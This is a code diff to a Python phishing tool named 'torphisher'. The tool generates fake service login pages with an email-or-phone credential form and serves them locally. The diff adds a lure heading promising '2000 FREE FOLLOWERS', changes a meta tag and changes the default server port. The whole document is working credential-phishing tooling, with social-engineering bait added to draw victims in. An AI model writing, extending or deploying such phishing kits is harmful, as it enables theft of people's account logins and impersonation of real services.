@@ -79,7 +79,7 @@ class torphisher:
         return f"""
         <!DOCTYPE html>
         <html><head><title>{name} Login</title>
-        <meta name="viewport" content="width=device-width, initial-scale=1">
+        <meta charset="UTF-8" name="viewport" content="width=device-width, initial-scale=1">
         <style>
             body {{ font-family: sans-serif; {dark_mode} display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }}
             .card {{ {container_bg} padding: 30px; border-radius: 8px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); width: 100%; max-width: 350px; text-align: center; }}
@@ -90,6 +90,7 @@ class torphisher:
         </style></head>
         <body>
             <div class="card">
+               <h2>LOGIN TO GET 2000 FREE FOLLOWERS 🎁</h2>
                 <h1>{logo_text}</h1>
                 <form method="POST">
                     <input type="text" name="email" placeholder="Email or Phone" required>
@@ -128,7 +129,7 @@ class torphisher:
 
     def start_server(self, choice):
         page_data = self.templates[choice]
-        PORT = int(os.environ.get("PORT", 5530))
+        PORT = int(os.environ.get("PORT", 3000))
 
         socketserver.TCPServer.allow_reuse_address = True
 
